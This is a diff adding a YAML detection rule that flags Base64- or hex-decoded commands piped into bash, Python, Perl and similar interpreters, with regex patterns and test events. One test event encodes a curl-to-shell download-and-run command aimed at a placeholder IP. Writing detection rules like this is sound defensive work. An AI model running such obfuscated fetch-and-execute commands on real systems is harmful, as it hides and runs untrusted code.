@@ -1,0 +1,41 @@
+id: linux-base64-to-shell
+name: Base64-decoded payload executed by a shell
+description: >-
+  A command decodes Base64 (or hex via xxd) and pipes the result into a shell
+  or interpreter, e.g. echo ... | base64 -d | bash. Used to hide payloads
+  from command-line inspection.
+severity: high
+category: defense_evasion
+os: linux
+mitre: [T1140, T1027, T1059.004]
+tags: [obfuscation]
+confidence: 0.75
+title: "Obfuscated shell payload executed on {{host}}"
+summary: "{{process.user}}: {{process.cmdline}}"
+potential_impact: >-
+  Hidden commands run on the host; common in exploitation payloads and
+  cryptominer droppers.
+recommended_response: >-
+  Decode the payload from the command line to see what was executed, then
+  investigate the parent process and any files or connections it created.
+false_positives:
+  - Deployment scripts that pass configuration as Base64 (rarely piped into a shell).
+detect:
+  match:
+    category: process
+    action: process_start
+    any:
+      - process.cmdline|regex: '\b(base64|openssl\s+(enc\s+)?base64)\s+(-d|--decode|-D)\b[^|]*\|\s*(sudo\s+)?(\S*/)?((ba|z|da|k)?sh|python[0-9.]*|perl|ruby|php)\b'
+      - process.cmdline|regex: '\bxxd\s+-r\s+-p\b[^|]*\|\s*(\S*/)?(ba)?sh\b'
+      - process.cmdline|regex: '\b(python[0-9.]*|perl)\b.*((b64decode|decode_base64).*\b(exec|eval|system)\s*\(|\b(exec|eval|system)\s*\(.*(b64decode|decode_base64))'
+tests:
+  - name: echo base64 pipe bash
+    expect: 2
+    events:
+      - {category: process, action: process_start, process: {name: bash, cmdline: "bash -c 'echo Y3VybCBodHRwOi8vMjAzLjAuMTEzLjUveCB8IHNo | base64 -d | bash'"}}
+      - {category: process, action: process_start, process: {name: python3, cmdline: "python3 -c \"import base64;exec(base64.b64decode('aW1wb3J0IG9z'))\""}}
+  - name: decoding to a file
+    expect: 0
+    events:
+      - {category: process, action: process_start, process: {name: base64, cmdline: "base64 -d cert.b64 > cert.pem"}}
+      - {category: process, action: process_start, process: {name: bash, cmdline: "bash -c 'base64 -d key.b64 | gpg --import'"}}
